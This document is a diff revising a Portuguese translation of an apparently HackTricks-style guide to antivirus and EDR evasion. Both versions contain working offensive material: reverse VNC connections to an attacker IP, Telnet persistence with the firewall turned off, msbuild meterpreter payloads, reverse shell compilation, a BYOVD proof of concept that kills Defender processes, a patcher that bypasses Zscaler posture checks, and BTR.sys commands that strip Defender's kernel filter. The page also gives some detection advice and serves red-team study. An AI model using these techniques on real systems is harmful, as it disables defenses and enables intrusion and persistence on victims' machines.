-### Limitações e pontos de pivô de detecção
+### <span class="translation-source-anchor" id="limitations-and-detection-pivots"></span>Limitações e pontos de detecção
 
-Código com uso intenso de reflection, carregamento dinâmico de assemblies, callbacks nativos arbitrários e estruturas x64 complexas retornadas para a memória WASM ainda podem exigir patches específicos para cada ferramenta ou falhar completamente. Sockets genéricos do WASI Preview 2 também podem chegar a stubs sem operação, então as ferramentas compatíveis usam shims de host específicos para cada protocolo. Valide cada comando em relação a uma build nativa, em vez de presumir paridade de recursos.<sup>[[44]](#references)[[45]](#references)</sup>
+Código que depende muito de reflexão, carregamento dinâmico de assemblies, callbacks nativos arbitrários e estruturas x64 complexas retornadas à memória WASM ainda podem exigir patches específicos para cada ferramenta ou falhar completamente. Sockets genéricos do WASI Preview 2 também podem chegar a stubs sem operação; por isso, as ferramentas compatíveis usam shims de host específicos para cada protocolo. Valide cada comando comparando-o com uma compilação nativa, em vez de presumir paridade de recursos.<sup>[[44]](#references)[[45]](#references)</sup>
 
-A técnica desloca a telemetria, em vez de tornar o payload invisível. A detecção pode se voltar para um PE que contenha ou materialize um módulo WASM, comportamento semelhante ao de um runtime Wazero, alocação e cópia incomuns de memória entre host e guest, dispatch genérico direto do Win32, anomalias de assinatura e recursos PE, além das chamadas de API e do tráfego de rede resultantes. Portanto, a ausência de eventos de carregamento do CLR, AMSI ou .NET ETW não deve ser tratada como evidência de que um processo é benigno.<sup>[[44]](#references)</sup>
+A técnica desloca a telemetria, em vez de tornar o payload invisível. A detecção pode se concentrar em um PE que contém ou materializa um módulo WASM, comportamento de um runtime semelhante ao Wazero, alocação e cópia incomuns de memória entre host e ambiente convidado, despacho Win32 direto genérico, anomalias de assinatura e recursos do PE, além das chamadas de API e do tráfego de rede resultantes. Portanto, a ausência de eventos de carregamento do CLR, AMSI ou ETW do .NET não deve ser tratada como evidência de que um processo é benigno.<sup>[[44]](#references)</sup>
 
-## Usando outras linguagens de programação
+## <span class="translation-source-anchor" id="using-other-programming-languages"></span>Usando outras linguagens de programação
 
-Conforme proposto em [**https://github.com/deeexcee-io/LOI-Bins**](https://github.com/deeexcee-io/LOI-Bins), é possível executar código malicioso usando outras linguagens, dando à máquina comprometida acesso **ao ambiente do interpretador instalado no compartilhamento SMB controlado pelo atacante**.
+Conforme proposto em [**https://github.com/deeexcee-io/LOI-Bins**](https://github.com/deeexcee-io/LOI-Bins), é possível executar código malicioso usando outras linguagens, dando à máquina comprometida acesso **ao ambiente de interpretador instalado no compartilhamento SMB controlado pelo atacante**.
 
-Ao permitir o acesso aos binários do interpretador e ao ambiente no compartilhamento SMB, você pode **executar código arbitrário nessas linguagens dentro da memória** da máquina comprometida.
+Ao permitir o acesso aos binários do interpretador e ao ambiente no compartilhamento SMB, você pode **executar código arbitrário nessas linguagens em memória** na máquina comprometida.
 
-O repositório indica que o Defender ainda verifica os scripts, mas, ao utilizar Go, Java, PHP etc., temos **mais flexibilidade para contornar assinaturas estáticas**. Testes com scripts de reverse shell aleatórios e não ofuscados nessas linguagens tiveram resultados positivos.
+O repositório indica: o Defender ainda verifica os scripts, mas, utilizando Go, Java, PHP etc., temos **mais flexibilidade para contornar assinaturas estáticas**. Os testes com scripts aleatórios de reverse shell, sem ofuscação, nessas linguagens foram bem-sucedidos.
 
-## Re-hospedagem de WebAssembly para evasão de análise estática
+## <span class="translation-source-anchor" id="webassembly-re-hosting-for-static-analysis-evasion"></span>Rehospedagem do WebAssembly para evasão de análise estática
 
 <a id="bridging-linear-memory-to-native-apis"></a>
 <a id="per-build-wasm-vm-polymorphism"></a>
@@ -676,71 +676,71 @@ virtualized-payload-execution.md#webassembly-re-hosting-for-static-analysis-evas
 
 ## TokenStomping
 
-O token stomping manipula o token de acesso de um produto de segurança, como um EDR ou AV. Reduzir os privilégios do token pode manter o processo em execução, impedindo-o de realizar ações privilegiadas de inspeção ou remediação.
+O token stomping manipula o token de acesso de um produto de segurança, como um EDR ou antivírus. Reduzir os privilégios do token pode manter o processo em execução, impedindo-o de realizar ações privilegiadas de inspeção ou remediação.
 
-Para evitar isso, o Windows poderia **impedir processos externos** de obter handles dos tokens de processos de segurança.
+Para evitar isso, o Windows poderia **impedir que processos externos** obtivessem identificadores dos tokens de processos de segurança.
 
 - [**https://github.com/pwn1sher/KillDefender/**](https://github.com/pwn1sher/KillDefender/)
 - [**https://github.com/MartinIngesen/TokenStomp**](https://github.com/MartinIngesen/TokenStomp)
 - [**https://github.com/nick-frischkorn/TokenStripBOF**](https://github.com/nick-frischkorn/TokenStripBOF)
 
-## Usando software confiável
+## <span class="translation-source-anchor" id="using-trusted-software"></span>Usando software confiável
 
-### Chrome Remote Desktop
+### <span class="translation-source-anchor" id="chrome-remote-desktop"></span>Área de trabalho remota do Chrome
 
-Conforme descrito [**nesta publicação do blog**](https://trustedsec.com/blog/abusing-chrome-remote-desktop-on-red-team-operations-a-practical-guide), é fácil simplesmente implantar o Chrome Remote Desktop no PC de uma vítima e, em seguida, usá-lo para assumir o controle e manter a persistência:<sup>[[35]](#references)</sup>
-1. Baixe em https://remotedesktop.google.com/, clique em "Set up via SSH" e, em seguida, clique no arquivo MSI para Windows para baixá-lo.
+Conforme descrito [**nesta publicação do blog**](https://trustedsec.com/blog/abusing-chrome-remote-desktop-on-red-team-operations-a-practical-guide), é fácil simplesmente implantar o Chrome Remote Desktop no PC de uma vítima e usá-lo para assumir o controle e manter a persistência:<sup>[[35]](#references)</sup>
+1. Baixe em https://remotedesktop.google.com/, clique em "Configurar via SSH" e, em seguida, clique no arquivo MSI para Windows para baixá-lo.
 2. Execute o instalador silenciosamente na máquina da vítima (requer privilégios de administrador): `msiexec /i chromeremotedesktophost.msi /qn`
-3. Volte à página do Chrome Remote Desktop e clique em next. O assistente solicitará autorização; clique no botão Authorize para continuar.
+3. Volte à página do Chrome Remote Desktop e clique em Avançar. O assistente pedirá sua autorização; clique no botão Autorizar para continuar.
 4. Execute o comando fornecido com os ajustes necessários: `"%PROGRAMFILES(X86)%\Google\Chrome Remote Desktop\CurrentVersion\remoting_start_host.exe" --code="YOUR_UNIQUE_CODE" --redirect-url="https://remotedesktop.google.com/_/oauthredirect" --name=%COMPUTERNAME% --pin=111111` (o parâmetro `--pin` define o PIN sem usar a interface gráfica).
  
 
-## Evasão avançada
+## <span class="translation-source-anchor" id="advanced-evasion"></span>Evasão avançada
 
 {{#ref}}
 virtualized-payload-execution.md
 {{#endref}}
 
-Evasão é um tema muito complexo; às vezes, é preciso levar em conta muitas fontes diferentes de telemetria em um único sistema, então é praticamente impossível permanecer completamente indetectável em ambientes maduros.
+A evasão é um tema muito complexo; às vezes, é preciso levar em conta muitas fontes diferentes de telemetria em um único sistema, então é praticamente impossível permanecer completamente indetectável em ambientes maduros.
 
-Cada ambiente que você enfrentar terá seus próprios pontos fortes e fracos.
+Cada ambiente em que você atuar terá seus próprios pontos fortes e fracos.
 
-Recomendo muito assistir a esta palestra de [@ATTL4S](https://twitter.com/DaniLJ94) para obter uma base sobre técnicas de evasão mais avançadas.
+Recomendo muito que você assista a esta palestra de [@ATTL4S](https://twitter.com/DaniLJ94) para conhecer melhor as técnicas avançadas de evasão.
 
 
 {{#ref}}
 https://vimeo.com/502507556?embedded=true&owner=32913914&source=vimeo_logo
 {{#endref}}
 
-Esta também é outra ótima palestra de [@mariuszbit](https://twitter.com/mariuszbit) sobre evasão em profundidade.
+Esta também é uma ótima palestra de [@mariuszbit](https://twitter.com/mariuszbit) sobre evasão em profundidade.
 
 
 {{#ref}}
 https://www.youtube.com/watch?v=IbA7Ung39o4
 {{#endref}}
 
-## **Técnicas antigas**
+## <span class="translation-source-anchor" id="old-techniques"></span>**Técnicas antigas**
 
-### **Verificar quais partes o Defender identifica como maliciosas**
+### <span class="translation-source-anchor" id="check-which-parts-defender-finds-as-malicious"></span>**Verifique quais partes o Defender considera maliciosas**
 
-Você pode usar o [**ThreatCheck**](https://github.com/rasta-mouse/ThreatCheck), que **remove partes do binário** até **descobrir qual parte o Defender** está identificando como maliciosa e a separa para você.\
-Outra ferramenta que faz **a mesma coisa é** [**avred**](https://github.com/dobin/avred), que oferece o serviço em uma interface web aberta em [**https://avred.r00ted.ch/**](https://avred.r00ted.ch/)
+Você pode usar o [**ThreatCheck**](https://github.com/rasta-mouse/ThreatCheck), que **removerá partes do binário** até **descobrir qual parte o Defender** está detectando como maliciosa e isolá-la para você.\
+Outra ferramenta que faz **a mesma coisa é** [**avred**](https://github.com/dobin/avred), com um serviço disponível na web em [**https://avred.r00ted.ch/**](https://avred.r00ted.ch/)
 
-### **Servidor Telnet**
+### <span class="translation-source-anchor" id="telnet-server"></span>**Servidor Telnet**
 
-Até o Windows 10, todas as versões do Windows vinham com um **servidor Telnet** que você podia instalar (como administrador) fazendo:
+Até o Windows 10, todas as versões do Windows incluíam um **servidor Telnet** que podia ser instalado (como administrador) com o seguinte comando:
 
 ```bash
 pkgmgr /iu:"TelnetServer" /quiet
 ```
 
-Faça-o **iniciar** quando o sistema for iniciado e **execute-o** agora:
+Faça com que ele **inicie** quando o sistema for iniciado e **execute-o** agora:
 
 ```bash
 sc config TlntSVR start= auto obj= localsystem
 ```
 
-**Alterar a porta do telnet** (stealth) e desativar o firewall:
+**Altere a porta do Telnet** (para ficar furtivo) e desative o firewall:
 
 ```
 tlntadmn config port=80
@@ -749,25 +749,25 @@ netsh advfirewall set allprofiles state off
 
 ### UltraVNC
 
-Baixe em: [http://www.uvnc.com/downloads/ultravnc.html](http://www.uvnc.com/downloads/ultravnc.html) (você quer os downloads dos binários, não o instalador)
+Baixe-o em: [http://www.uvnc.com/downloads/ultravnc.html](http://www.uvnc.com/downloads/ultravnc.html) (você quer os downloads dos binários, não o instalador)
 
 **NO HOST**: Execute _**winvnc.exe**_ e configure o servidor:
 
-- Ative a opção _Disable TrayIcon_
-- Defina uma senha em _VNC Password_
-- Defina uma senha em _View-Only Password_
+- Ative a opção _Desativar ícone da bandeja_
+- Defina uma senha em _Senha VNC_
+- Defina uma senha em _Senha somente para visualização_
 
-Em seguida, mova o binário _**winvnc.exe**_ e o arquivo _**UltraVNC.ini**_ recém-criado para dentro da **vítima**
+Em seguida, mova o binário _**winvnc.exe**_ e o arquivo **recém** criado _**UltraVNC.ini**_ para dentro da **vítima**
 
-#### **Conexão reversa**
+#### <span class="translation-source-anchor" id="reverse-connection"></span>**Conexão reversa**
 
-O **atacante** deve **executar dentro do** seu **host** o binário `vncviewer.exe -listen 5900` para que ele fique **preparado** para receber uma **conexão VNC** reversa. Então, dentro da **vítima**: Inicie o daemon winvnc `winvnc.exe -run` e execute `winwnc.exe [-autoreconnect] -connect <attacker_ip>::5900`
+O **invasor** deve **executar no** seu **host** o binário `vncviewer.exe -listen 5900` para que ele fique **preparado** para receber uma **conexão VNC** reversa. Em seguida, dentro da **vítima**: inicie o daemon winvnc `winvnc.exe -run` e execute `winwnc.exe [-autoreconnect] -connect <attacker_ip>::5900`
 
-**AVISO:** Para manter a discrição, não faça algumas coisas
+**AVISO:** Para manter a discrição, você não deve fazer algumas coisas
 
-- Não inicie o `winvnc` se ele já estiver em execução, ou você acionará um [popup](https://i.imgur.com/1SROTTl.png). Verifique se está em execução com `tasklist | findstr winvnc`
-- Não inicie o `winvnc` sem o `UltraVNC.ini` no mesmo diretório, ou a [janela de configuração](https://i.imgur.com/rfMQWcf.png) será aberta
-- Não execute `winvnc -h` para obter ajuda, ou você acionará um [popup](https://i.imgur.com/oc18wcu.png)
+- Não inicie `winvnc` se ele já estiver em execução, ou você acionará um [pop-up](https://i.imgur.com/1SROTTl.png). verifique se está em execução com `tasklist | findstr winvnc`
+- Não inicie `winvnc` sem `UltraVNC.ini` no mesmo diretório, ou isso fará com que a [janela de configuração](https://i.imgur.com/rfMQWcf.png) seja aberta
+- Não execute `winvnc -h` para obter ajuda, ou você acionará um [pop-up](https://i.imgur.com/oc18wcu.png)
 
 ### GreatSCT
 
@@ -793,7 +793,7 @@ generate #payload is the default name
 #This will generate a meterpreter xml and a rcc file for msfconsole
 ```
 
-Agora **inicie o lister** com `msfconsole -r file.rc` e **execute** o **payload xml** com:
+Agora **inicie o listener** com `msfconsole -r file.rc` e **execute** o **payload XML** com:
 
 ```
 C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe payload.xml
@@ -801,13 +801,13 @@ C:\Windows\Microsoft.NET\Framework\v4.0.30319\msbuild.exe payload.xml
 
 **O Defender atual encerrará o processo muito rapidamente.**
 
-### Compilando nosso próprio reverse shell
+### <span class="translation-source-anchor" id="compiling-our-own-reverse-shell"></span>Compilando nosso próprio shell reverso
 
 https://medium.com/@Bank_Security/undetectable-c-c-reverse-shells-fab4c0ec4f15
 
-#### Primeiro Revershell em C#
+#### <span class="translation-source-anchor" id="first-c-revershell"></span>Primeiro shell reverso em C#
 
-Compile com:
+Compile-o com:
 
 ```
 c:\windows\Microsoft.NET\Framework\v4.0.30319\csc.exe /t:exe /out:back2.exe C:\Users\Public\Documents\Back1.cs.txt
@@ -892,7 +892,7 @@ namespace ConnectBack
 }
 ```
 
-### C# usando o compilador
+### <span class="translation-source-anchor" id="c-using-compiler"></span>Compilador C#
 
 ```
 C:\Windows\Microsoft.NET\Framework\v4.0.30319\Microsoft.Workflow.Compiler.exe REV.txt.txt REV.shell.txt
@@ -934,11 +934,11 @@ i686-w64-mingw32-g++ prometheus.cpp -o prometheus.exe -lws2_32 -s -ffunction-sec
 - [http://www.labofapenetrationtester.com/2016/05/practical-use-of-javascript-and-com-for-pentesting.html](http://www.labofapenetrationtester.com/2016/05/practical-use-of-javascript-and-com-for-pentesting.html)
 - [http://niiconsulting.com/checkmate/2018/06/bypassing-detection-for-a-reverse-meterpreter-shell/](http://niiconsulting.com/checkmate/2018/06/bypassing-detection-for-a-reverse-meterpreter-shell/)
 
-### Usando Python para criar exemplos de injetores:
+### <span class="translation-source-anchor" id="using-python-for-build-injectors-example"></span>Usando Python para criar injetores — exemplo:
 
 - [https://github.com/cocomelonc/peekaboo](https://github.com/cocomelonc/peekaboo)
 
-### Outras ferramentas
+### <span class="translation-source-anchor" id="other-tools"></span>Outras ferramentas
 
 ```bash
 # Veil Framework:
@@ -965,27 +965,27 @@ https://github.com/TheWover/donut
 https://github.com/praetorian-code/vulcan
 ```
 
-### Mais
+### <span class="translation-source-anchor" id="more"></span>Mais
 
 - [https://github.com/Seabreg/Xeexe-TopAntivirusEvasion](https://github.com/Seabreg/Xeexe-TopAntivirusEvasion)
 
-## Bring Your Own Vulnerable Driver (BYOVD) – Eliminando AV/EDR a partir do espaço do kernel
+## <span class="translation-source-anchor" id="bring-your-own-vulnerable-driver-byovd--killing-avedr-from-kernel-space"></span>Traga seu próprio driver vulnerável (BYOVD) – eliminando AV/EDR a partir do espaço do kernel
 
-Storm-2603 usou um pequeno utilitário de console conhecido como **Antivirus Terminator** para desativar as proteções de endpoint antes de implantar ransomware. A ferramenta traz seu **próprio driver vulnerável, mas *assinado*** e abusa dele para executar operações privilegiadas no kernel que nem mesmo os serviços AV Protected-Process-Light (PPL) conseguem bloquear.<sup>[[12]](#references)</sup>
+Storm-2603 usou um pequeno utilitário de console conhecido como **Antivirus Terminator** para desativar as proteções de endpoint antes de instalar ransomware. A ferramenta traz seu **próprio driver vulnerável, mas assinado** , e o explora para executar operações privilegiadas no kernel que nem mesmo os serviços AV Protected-Process-Light (PPL) conseguem bloquear.<sup>[[12]](#references)</sup>
 
 Principais conclusões
-1. **Driver assinado**: O arquivo gravado no disco é `ServiceMouse.sys`, mas o binário é o driver legitimamente assinado `AToolsKrnl64.sys`, do “System In-Depth Analysis Toolkit” da Antiy Labs. Como o driver possui uma assinatura válida da Microsoft, ele é carregado mesmo quando o Driver-Signature-Enforcement (DSE) está habilitado.
+1. **Driver assinado**: o arquivo gravado no disco é `ServiceMouse.sys`, mas o binário é o driver legitimamente assinado `AToolsKrnl64.sys`, do “System In-Depth Analysis Toolkit” da Antiy Labs. Como o driver tem uma assinatura válida da Microsoft, ele é carregado mesmo quando o Driver-Signature-Enforcement (DSE) está habilitado.
 2. **Instalação do serviço**:
    ```powershell
    sc create ServiceMouse type= kernel binPath= "C:\Windows\System32\drivers\ServiceMouse.sys"
    sc start  ServiceMouse
    ```
-   A primeira linha registra o driver como um **serviço do kernel** e a segunda o inicia, tornando `\\.\ServiceMouse` acessível a partir do userland.
+   A primeira linha registra o driver como um **serviço do kernel** e a segunda o inicia, tornando `\\.\ServiceMouse` acessível a partir do espaço do usuário.
 3. **IOCTLs expostos pelo driver**
-   | Código IOCTL | Capacidade                              |
+   | Código IOCTL | Recurso                              |
    |-----------:|-----------------------------------------|
-   | `0x99000050` | Encerrar qualquer processo pelo PID (usado para encerrar serviços do Defender/EDR) |
-   | `0x990000D0` | Excluir qualquer arquivo do disco |
+   | `0x99000050` | Encerrar um processo arbitrário por PID (usado para eliminar serviços do Defender/EDR) |
+   | `0x990000D0` | Excluir um arquivo arbitrário do disco |
    | `0x990001D0` | Descarregar o driver e remover o serviço |
 
    Prova de conceito mínima em C:
@@ -1000,28 +1000,28 @@ Principais conclusões
        return 0;
    }
    ```
-4. **Por que funciona**: BYOVD ignora completamente as proteções em user-mode; o código executado no kernel pode abrir processos *protegidos*, encerrá-los ou adulterar objetos do kernel, independentemente de PPL/PP, ELAM ou outros recursos de hardening.
+4. **Por que funciona**: o BYOVD ignora completamente as proteções do modo de usuário; o código executado no kernel pode abrir processos *protegidos* , encerrá-los ou adulterar objetos do kernel, independentemente de PPL/PP, ELAM ou outros recursos de proteção.
 
 Detecção / Mitigação
-•  Ative a lista de bloqueio de drivers vulneráveis da Microsoft (`HVCI`, `Smart App Control`) para que o Windows se recuse a carregar `AToolsKrnl64.sys`.
-•  Monitore a criação de novos serviços do *kernel* e gere alertas quando um driver for carregado de um diretório com permissão de escrita para todos ou não estiver na allow-list.
-•  Fique atento a handles de user-mode para objetos de dispositivo personalizados, seguidos por chamadas suspeitas a `DeviceIoControl`.
+•  Habilite a lista de bloqueio de drivers vulneráveis da Microsoft (`HVCI`, `Smart App Control`) para que o Windows se recuse a carregar `AToolsKrnl64.sys`.
+•  Monitore a criação de novos serviços de *kernel* e gere alertas quando um driver for carregado de um diretório com permissão de gravação para todos ou não estiver na lista de permissões.
+•  Monitore identificadores do modo de usuário para objetos de dispositivo personalizados, seguidos de chamadas suspeitas a `DeviceIoControl`.
 
-### Bypass das verificações de postura do Zscaler Client Connector por meio de patching de binários em disco
+### <span class="translation-source-anchor" id="bypassing-zscaler-client-connector-posture-checks-via-on-disk-binary-patching"></span>Contornando as verificações de postura do Zscaler Client Connector por meio da aplicação de patches em binários no disco
 
-O **Client Connector** da Zscaler aplica regras de postura do dispositivo localmente e depende do Windows RPC para comunicar os resultados a outros componentes. Duas decisões de design frágeis tornam possível um bypass completo:
+O **Client Connector** da Zscaler aplica regras de postura do dispositivo localmente e depende do RPC do Windows para comunicar os resultados a outros componentes. Duas decisões de projeto frágeis tornam possível contorná-las completamente:
 
 1. A avaliação da postura ocorre **inteiramente no lado do cliente** (um booleano é enviado ao servidor).
-2. Os endpoints RPC internos validam apenas se o executável que se conecta é **assinado pela Zscaler** (via `WinVerifyTrust`).<sup>[[11]](#references)</sup>
+2. Os endpoints RPC internos apenas validam se o executável que se conecta está **assinado pela Zscaler** (por meio de `WinVerifyTrust`).<sup>[[11]](#references)</sup>
 
-Ao **aplicar patches em quatro binários assinados no disco**, ambos os mecanismos podem ser neutralizados:
+Ao **corrigir quatro binários assinados no disco** , ambos os mecanismos podem ser neutralizados:
 
-| Binário | Lógica original alterada | Resultado |
+| Binário | Lógica original corrigida | Resultado |
 |--------|------------------------|---------|
-| `ZSATrayManager.exe` | `devicePostureCheck() → return 0/1` | Sempre retorna `1`, fazendo com que todas as verificações sejam aprovadas |
-| `ZSAService.exe` | Chamada indireta a `WinVerifyTrust` | Substituída por NOP ⇒ qualquer processo (mesmo sem assinatura) pode se conectar aos pipes RPC |
+| `ZSATrayManager.exe` | `devicePostureCheck() → return 0/1` | Sempre retorna `1`, então todas as verificações são aprovadas |
+| `ZSAService.exe` | Chamada indireta para `WinVerifyTrust` | Substituída por NOP ⇒ qualquer processo (mesmo sem assinatura) pode se conectar aos pipes RPC |
 | `ZSATrayHelper.dll` | `verifyZSAServiceFileSignature()` | Substituída por `mov eax,1 ; ret` |
-| `ZSATunnel.exe` | Verificações de integridade do túnel | Desviadas |
+| `ZSATunnel.exe` | Verificações de integridade do túnel | Desviadas por curto-circuito |
 
 Trecho mínimo do patcher:
 
@@ -1039,21 +1039,21 @@ with open("ZSATrayManager.exe", "r+b") as f:
         f.write(replacement)
 ```
 
-Depois de substituir os arquivos originais e reiniciar a stack de serviços:
+Após substituir os arquivos originais e reiniciar a pilha de serviços:
 
-* **Todas** as verificações de postura exibem **verde/conforme**.
-* Binários não assinados ou modificados conseguem abrir os endpoints RPC de named pipe (por exemplo, `\\RPC Control\\ZSATrayManager_talk_to_me`).
-* O host comprometido obtém acesso irrestrito à rede interna definida pelas políticas do Zscaler.
+* **Todas** as verificações de postura aparecem como **verdes/aprovadas**.
+* Binários sem assinatura ou modificados podem abrir os endpoints RPC de named pipe (por exemplo, `\\RPC Control\\ZSATrayManager_talk_to_me`).
+* O host comprometido obtém acesso irrestrito à rede interna definida pelas políticas da Zscaler.
 
-Este estudo de caso demonstra como decisões de confiança puramente do lado do cliente e verificações simples de assinatura podem ser contornadas com alguns patches de bytes.
+Este estudo de caso demonstra como decisões de confiança puramente do lado do cliente e verificações simples de assinatura podem ser contornadas com algumas alterações de bytes.
 
-## Abuso de funcionalidade confiável do Microsoft Defender `BTR.sys`
+## <span class="translation-source-anchor" id="microsoft-defender-btrsys-trusted-functionality-abuse"></span>Abuso da funcionalidade confiável de `BTR.sys` do Microsoft Defender
 
-O driver **Boot-Time Removal** do Defender é um contraexemplo útil ao BYOVD clássico. `BTR.sys` é um componente legítimo de remediação assinado pela Microsoft, sem bug de corrupção de memória e sem interface IOCTL; depois de obter acesso de administrador e `SeLoadDriverPrivilege`, um operador pode, em vez disso, forjar sua transação privada de remediação e obter as operações pretendidas de arquivo/registro em Ring-0. Isso é uma **primitiva de neutralização de AV/EDR pós-comprometimento, não de acesso inicial nem de escalonamento de privilégios**, e o driver pode ser extraído do recurso `BOOTTIMETOOL` do próprio `MpEngine.dll` do alvo, em vez de importar um driver de terceiros que chamaria atenção.<sup>[[36]](#references)</sup>
+O driver de **Remoção na Inicialização** do Defender é um contraexemplo útil ao BYOVD clássico. `BTR.sys` é um componente legítimo de remediação, assinado pela Microsoft, sem vulnerabilidade de corrupção de memória nem interface IOCTL; após obter acesso de administrador e `SeLoadDriverPrivilege`, um operador pode, em vez disso, forjar sua transação privada de remediação e obter as operações pretendidas de arquivo/registro no Ring 0. Este é um **mecanismo de neutralização de AV/EDR após o comprometimento, não de acesso inicial nem de elevação de privilégios**, e o driver pode ser extraído do recurso `MpEngine.dll` `BOOTTIMETOOL` do próprio alvo, em vez de importar um driver chamativo de terceiros.<sup>[[36]](#references)</sup>
 
-### Preparação do driver one-shot
+### <span class="translation-source-anchor" id="staging-the-one-shot-driver"></span>Preparação do driver de uso único
 
-Normalmente, o Defender grava o recurso como um arquivo aleatório `[a-z]{8}.sys` e registra um serviço de kernel com nome semelhante. `DriverEntry` lê o valor `Args` do serviço, abre o ADS NTFS referenciado, descriptografa e valida a lista de ações, grava o feedback e retorna `0xC0000056` (`STATUS_DELETE_PENDING`) após a execução bem-sucedida, para que o driver seja descarregado em vez de permanecer residente. Um serviço forjado tem os seguintes valores característicos.<sup>[[36]](#references)[[37]](#references)</sup>
+O Defender normalmente grava o recurso como um arquivo `[a-z]{8}.sys` aleatório e registra um serviço de kernel com nome semelhante. `DriverEntry` lê o valor `Args` do serviço, abre o ADS NTFS referenciado, descriptografa e valida a lista de ações, grava o feedback e retorna `0xC0000056` (`STATUS_DELETE_PENDING`) após a execução bem-sucedida, para que o driver seja descarregado em vez de permanecer residente. Um serviço forjado tem os seguintes valores característicos.<sup>[[36]](#references)[[37]](#references)</sup>
 
 ```text
 Type         = 1
@@ -1064,24 +1064,24 @@ Group        = Boot Bus Extender
 Args         = C:\Windows\System32\drivers\<random>.sys:changelist
 ```
 
-O stream `:changelist` contém um blob criptografado com RC4. As builds analisadas reutilizam uma chave fixa de 256 bytes, portanto a criptografia não é uma barreira de autorização. Um plaintext válido contém um cabeçalho global de 24 bytes (`Magic=0xFEE1DEAD`, `Version=2`, `PayloadOffset=0x10`, CRC do cabeçalho e um ID de transação derivado do payload), seguido de um caminho de feedback UTF-16 terminado em nulo e qualquer número de itens. Cada item tem um cabeçalho de 16 bytes (`DataSize`, `Action`, `HeaderCRC`, `DataCRC`), além de dados específicos da ação que terminam em **exatamente quatro bytes NUL**. Cada região do cabeçalho/dados é verificada individualmente com CRC-32, polinômio `0xEDB88320`, estado inicial `0xFFFFFFFF` e **sem XOR final** (`~CRC32`); o estado do CRC é redefinido para cada região.<sup>[[36]](#references)[[37]](#references)</sup>
+O fluxo `:changelist` contém um único blob criptografado com RC4. As compilações analisadas reutilizam uma chave fixa de 256 bytes, portanto a criptografia não constitui uma barreira de autorização. Um texto simples válido contém um cabeçalho global de 24 bytes (`Magic=0xFEE1DEAD`, `Version=2`, `PayloadOffset=0x10`, CRC do cabeçalho e um ID de transação derivado do payload), seguido por um caminho de feedback UTF-16 terminado em nulo e qualquer número de itens. Cada item contém um cabeçalho de 16 bytes (`DataSize`, `Action`, `HeaderCRC`, `DataCRC`) mais dados específicos da ação, terminados em **exatamente quatro bytes NUL**. Cada região de cabeçalho/dados é verificada independentemente com o polinômio CRC-32 `0xEDB88320`, estado inicial `0xFFFFFFFF` e **sem XOR final** (`~CRC32`); o estado do CRC é reinicializado para cada região.<sup>[[36]](#references)[[37]](#references)</sup>
 
 Os IDs de ação aceitos expõem estas primitivas do kernel.<sup>[[36]](#references)[[37]](#references)</sup>
 
 | ID | Dados do item | Resultado |
 | --- | --- | --- |
-| 1 | `[caminho UTF-16]` | Excluir um arquivo, incluindo um arquivo bloqueado |
-| 2 | `[caminho UTF-16]` | Remover um diretório vazio |
-| 3 | `[Flags][origem][destino]` | Mover um arquivo para um caminho protegido escolhido pelo atacante; um destino vazio significa excluir |
-| 4 | `[Flags][caminho da chave]` | Excluir recursivamente uma chave do registro |
-| 5 | `[Flags][caminho da chave + "\\" + valor]` | Excluir um valor do registro |
-| 6 | `[Flags][tipo][tamanho][caminho da chave + "\\" + valor][dados]` | Criar/atualizar um valor do registro e criar os caminhos de chave ausentes |
+| 1 | `[UTF-16 path]` | Excluir um arquivo, inclusive um arquivo bloqueado |
+| 2 | `[UTF-16 path]` | Remover um diretório vazio |
+| 3 | `[Flags][source][destination]` | Mover um arquivo para um caminho protegido escolhido pelo atacante; um destino vazio significa excluir |
+| 4 | `[Flags][key path]` | Excluir recursivamente uma chave do Registro |
+| 5 | `[Flags][key path + "\\" + value]` | Excluir um valor do Registro |
+| 6 | `[Flags][type][size][key path + "\\" + value][data]` | Criar/atualizar um valor do Registro e criar caminhos de chave inexistentes |
 
-Para as ações 5 e 6, o separador de chave/valor no formato transmitido são **duas barras invertidas consecutivas**; um caminho formatado convencionalmente não será dividido corretamente. O arquivo de feedback espelha, em grande parte, a solicitação, mas os primeiros quatro bytes de dados de cada item passam a conter o `NTSTATUS` resultante. Para as ações 1 e 2, que não têm um campo de flags inicial, o BTR desloca o caminho para os quatro bytes reservados finais para abrir espaço para esse status.<sup>[[36]](#references)</sup>
+Para as ações 5 e 6, o separador entre chave e valor transmitido é **duas barras invertidas consecutivas**; um caminho formatado convencionalmente não será dividido corretamente. O arquivo de feedback espelha em grande parte a solicitação, mas os quatro primeiros bytes de dados de cada item passam a conter seu `NTSTATUS` resultante. Nas ações 1 e 2, que não têm um campo de sinalizadores inicial, o BTR desloca o caminho para os quatro bytes reservados finais a fim de abrir espaço para esse status.<sup>[[36]](#references)</sup>
 
-### Fluxo de trabalho do `BTR_CLI` e janela de inicialização antecipada
+### <span class="translation-source-anchor" id="btr_cli-workflow-and-early-boot-window"></span>Fluxo de trabalho do `BTR_CLI` e janela de inicialização antecipada
 
-[`BTR_CLI`](https://github.com/Dump-GUY/BTR_CLI) implementa a cadeia completa: extrair `BTR.sys` do Defender local, criar `<random>.sys:changelist` e um stream de feedback, serializar/verificar somas de verificação/criptografar ações encadeadas, criar diretamente a chave do registro do serviço e, em seguida, chamar `NtLoadDriver` para `-trigger now` ou deixar o driver como um driver de inicialização do sistema para `-trigger boot`. A preparação direta do registro evita o fluxo normal de `CreateServiceW` do SCM e, portanto, **não** gera o Event ID 7045 de instalação de serviço. Os artefatos acionados na inicialização podem ser removidos posteriormente com `BTR_CLI.exe -cleanup <service_name>`.<sup>[[36]](#references)[[37]](#references)</sup>
+O [`BTR_CLI`](https://github.com/Dump-GUY/BTR_CLI) implementa a cadeia completa: extrai `BTR.sys` do Defender local, cria `<random>.sys:changelist` e um fluxo de feedback, serializa/calcula os checksums/criptografa ações encadeadas, cria diretamente a chave de Registro do serviço e, em seguida, chama `NtLoadDriver` para `-trigger now` ou deixa-o como um driver iniciado pelo sistema para `-trigger boot`. O preparo direto no Registro evita o caminho normal do SCM `CreateServiceW` e, portanto, **não** gera o Event ID 7045 de instalação do serviço. Artefatos acionados na inicialização podem ser removidos posteriormente com `BTR_CLI.exe -cleanup <service_name>`.<sup>[[36]](#references)[[37]](#references)</sup>
 
 ```powershell
 # Runtime: remove protected security-service registrations from Ring 0
@@ -1091,30 +1091,30 @@ BTR_CLI.exe -chain -item "4|HKLM\SYSTEM\CurrentControlSet\Services\WdFilter" -it
 BTR_CLI.exe -a 1 -s "C:\Windows\System32\drivers\wd\WdFilter.sys" -trigger boot
 ```
 
